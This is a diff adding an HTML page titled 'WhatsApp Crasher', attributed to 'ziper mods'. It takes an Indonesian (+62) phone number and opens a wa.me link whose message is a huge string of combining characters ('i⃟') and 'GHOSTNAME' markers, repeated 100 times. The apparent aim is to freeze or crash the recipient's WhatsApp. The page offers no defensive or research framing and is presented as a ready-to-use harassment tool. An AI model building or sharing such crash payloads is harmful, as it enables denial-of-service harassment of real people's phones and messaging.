@@ -1,0 +1,134 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta name="viewport" content="width=device-width, initial-scale=1.0"> <!-- Added for mobile responsiveness -->
+    <style>
+        body {
+            margin: 0;
+            font-family: Arial, sans-serif;
+            background: #0b0b12;
+            color: #fff;
+        }
+
+        .container {
+            padding: 8px;
+            max-width: 100%; /* Adjusted for full width on mobile, but constrained by screen */
+            margin: 0 auto;
+        }
+
+        .card {
+            background: rgba(20, 20, 30, 0.85);
+            border-radius: 9px;
+            padding: 12px; /* Slightly increased for better touch interaction on mobile */
+            margin-bottom: 12px; /* Slightly increased for spacing on small screens */
+            box-shadow: 0 0 10px rgba(180, 80, 255, .25);
+        }
+
+        .member {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+        }
+
+        .member small {
+            color: #aaa;
+        }
+
+        input, select {
+            width: 100%;
+            padding: 10px; /* Increased for easier tapping on mobile */
+            margin-top: 6px;
+            border-radius: 7px;
+            border: none;
+            background: #1b1b28;
+            color: #fff;
+            font-size: 16px; /* Set to 16px to prevent zoom on iOS/Android inputs */
+        }
+
+        label {
+            font-size: 14px; /* Adjusted for readability on mobile */
+            color: #aaa;
+        }
+       
+
+        button {
+            width: 100%;
+            padding: 12px; /* Increased for better touch targets */
+            margin-top: 12px;
+            border: none;
+            border-radius: 10px;
+            background: #b84cff;
+            font-size: 16px; /* Increased for mobile readability and touch */
+            font-weight: bold;
+            cursor: pointer;
+        }
+
+        button:active {
+            transform: scale(.98);
+        }
+
+        .nav {
+            position: fixed;
+            bottom: 0;
+            left: 0;
+            right: 0;
+            background: #0f0f18;
+            display: flex;
+            justify-content: space-around;
+            padding: 8px 0; /* Adjusted for mobile spacing */
+            font-size: 14px; /* Slightly increased for mobile */
+        }
+
+        .nav span {
+            color: #888;
+        }
+
+        .nav .active {
+            color: #ff4d8d;
+        }
+
+        /* Added media query for very small screens */
+        @media (max-width: 480px) {
+            .container {
+                padding: 4px; /* Reduce padding on very small screens */
+            }
+            .card {
+                padding: 8px;
+                margin-bottom: 8px;
+            }
+            button {
+                padding: 10px;
+            }
+        }
+    </style>
+</head>
+
+<body>
+    <div class="container">
+        <!-- MEMBER CARD -->
+        <div class="card member">
+            <div>
+                <b>ziper mods</b><br>
+                <small>owner</small>
+            </div>
+            <small>EXP: 2999</small>
+        </div>
+    </div>
+
+    <h2>WhatsApp Crasher</h2>
+    <input id="nomor" type="text" placeholder="+62xxxx">
+    <button onclick="crashWA()">Crash WA</button>
+
+    <script>
+        function crashWA() {
+            let nomor = document.getElementById('nomor').value;
+            if (!nomor.startsWith('+62')) {
+                alert('Gunakan format +62xxxx');
+                return;
+            }
+            let link = `https://wa.me/${nomor}?text=${'*~i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟~* ~*GHOSTNAME*~*~i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟~* ~*GHOSTNAME*~*~i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟~* ~*GHOSTNAME*~*~i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟i⃟~* ~*GHOSTNAME*~'.repeat(100)}`;
+            window.open(link);
+        }
+    </script>
+</body>
+</html>
